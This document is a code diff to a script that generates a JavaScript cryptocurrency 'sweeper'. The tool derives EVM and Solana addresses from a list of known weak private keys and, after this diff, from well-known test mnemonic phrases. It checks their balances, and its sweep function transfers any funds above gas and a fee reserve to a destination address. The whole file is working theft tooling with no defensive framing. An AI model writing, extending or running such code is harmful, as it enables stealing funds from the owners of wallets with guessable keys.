@@ -2,7 +2,7 @@
 set -euo pipefail
 
 cat > src/core.js <<'X'
-import { HDNodeWallet, Wallet, formatUnits, getBytes } from 'ethers';
+import { HDNodeWallet, Wallet, Mnemonic, formatUnits, getBytes } from 'ethers';
 import { ed25519 } from '@noble/curves/ed25519';
 import { hmac } from '@noble/hashes/hmac';
 import { sha512 } from '@noble/hashes/sha512';
@@ -15,12 +15,14 @@ export const CHAINS = {
     rpcs:['https://solana-rpc.publicnode.com','https://api.mainnet-beta.solana.com'],
     exp:'https://solscan.io/tx/' },
   base: { key:'base', label:'BASE', sym:'ETH', kind:'evm', id:8453, dec:18, price:3000, gl:21000n,
+    res:3000000000000n,
     rpcs:['https://base-rpc.publicnode.com','https://mainnet.base.org'],
     exp:'https://basescan.org/tx/' },
   pol: { key:'pol', label:'POL', sym:'POL', kind:'evm', id:137, dec:18, price:0.4, gl:21000n,
     rpcs:['https://polygon-bor-rpc.publicnode.com','https://polygon-rpc.com'],
     exp:'https://polygonscan.com/tx/' },
   arb: { key:'arb', label:'ARB', sym:'ETH', kind:'evm', id:42161, dec:18, price:3000, gl:21000n,
+    res:1500000000000n,
     rpcs:['https://arbitrum-one-rpc.publicnode.com','https://arb1.arbitrum.io/rpc'],
     exp:'https://arbiscan.io/tx/' },
   bnb: { key:'bnb', label:'BNB', sym:'BNB', kind:'evm', id:56, dec:18, price:600, gl:21000n,
@@ -60,22 +62,37 @@ export function slip10(seed, path) {
   return k;
 }
 
+const isPhrase = (s) => String(s).trim().includes(' ');
+
 export const hex32 = (h) => {
   const s = String(h).replace(/^0x/i, '').padStart(64, '0').slice(-64);
   if (!/^[0-9a-f]{64}$/i.test(s)) throw new Error(`semilla inválida: ${h}`);
   return '0x' + s;
 };
 
-// '@' = la clave tal cual (dirección de la clave débil)
-// 'm' = raíz HD; el resto = rutas BIP44
 export const dEvm = (sec, p) => {
+  if (isPhrase(sec)) {
+    const root = HDNodeWallet.fromPhrase(String(sec).trim());
+    const w = (p === '@' || p === 'm') ? root : root.derivePath(p);
+    return { address: w.address, wallet: w, pk: w.privateKey };
+  }
   const k = getBytes(hex32(sec));
+  if (/^0x0{64}$/.test(hex32(sec))) {
+    const root = HDNodeWallet.fromSeed(k);
+    const w = (p === '@' || p === 'm') ? root : root.derivePath(p);
+    return { address: w.address, wallet: w, pk: w.privateKey };
+  }
   if (p === '@') { const w = new Wallet(k); return { address: w.address, wallet: w, pk: w.privateKey }; }
   const root = HDNodeWallet.fromSeed(k);
   const w = p === 'm' ? root : root.derivePath(p);
   return { address: w.address, wallet: w, pk: w.privateKey };
 };
+
 export const dSol = (sec, p) => {
+  if (isPhrase(sec)) {
+    const s = slip10(getBytes(Mnemonic.fromPhrase(String(sec).trim()).computeSeed()), p === '@' ? 'm' : p);
+    return { address: base58.encode(ed25519.getPublicKey(s)), seed: s };
+  }
   const k = getBytes(hex32(sec));
   const s = p === '@' ? k : slip10(k, p);
   return { address: base58.encode(ed25519.getPublicKey(s)), seed: s };
@@ -91,17 +108,24 @@ export const WEAK = [...seq(20),
   '5de4111afa1a4b94908f83103eb1f1706367c2e68ca870fc3fb9a804cdab365a',
 ].map(hex32);
 
+export const PHRASES = [
+  'abandon abandon abandon abandon abandon abandon abandon abandon abandon abandon abandon about',
+  'test test test test test test test test test test test junk',
+  'legal winner thank year wave sausage worth useful legal winner thank yellow',
+  'zoo zoo zoo zoo zoo zoo zoo zoo zoo zoo zoo wrong',
+];
+
 export const PE = ['@', 'm', "m/44'/60'/0'/0/0", "m/44'/60'/0'/0/1", "m/44'/60'/0'/0/2"];
 export const PS = ['@', 'm', "m/44'/501'/0'/0'", "m/44'/501'/1'/0'"];
 
 export const corpus = (kind) => {
   const paths = kind === 'evm' ? PE : PS;
   const out = [];
-  for (const s of WEAK) for (const p of paths) out.push({ s, p });
+  for (const s of [...WEAK, ...PHRASES]) for (const p of paths) out.push({ s, p });
   return out;
 };
 
-const fmt = (v, d) => {
+export const fmt = (v, d) => {
   const s = formatUnits(v, d);
   const [i, f] = s.split('.');
   if (i.length > 9) return i.slice(0, 9);
@@ -152,8 +176,9 @@ export async function sweep(c, src, dest, log) {
     } catch (_) {}
 
     const cost = c.gl * gp;
-    if (bal <= cost) { log.red(`${fmt(bal,c.dec)} ≤ gas ${fmt(cost,c.dec)} · descartada`); return null; }
-    const net = bal - cost;
+    const res = c.res ?? 0n;
+    if (bal <= cost + res) { log.red(`${fmt(bal,c.dec)} ≤ gas ${fmt(cost + res,c.dec)} · descartada`); return null; }
+    const net = bal - cost - res;
     if (net <= 0n) { log.red('neto 0 · descartada'); return null; }
     const usd = num(net, c.dec) * c.price;
     log.green(`HALLAZGO ${fmt(bal,c.dec)} ${c.sym} · neto $${usd.toFixed(4)}`);
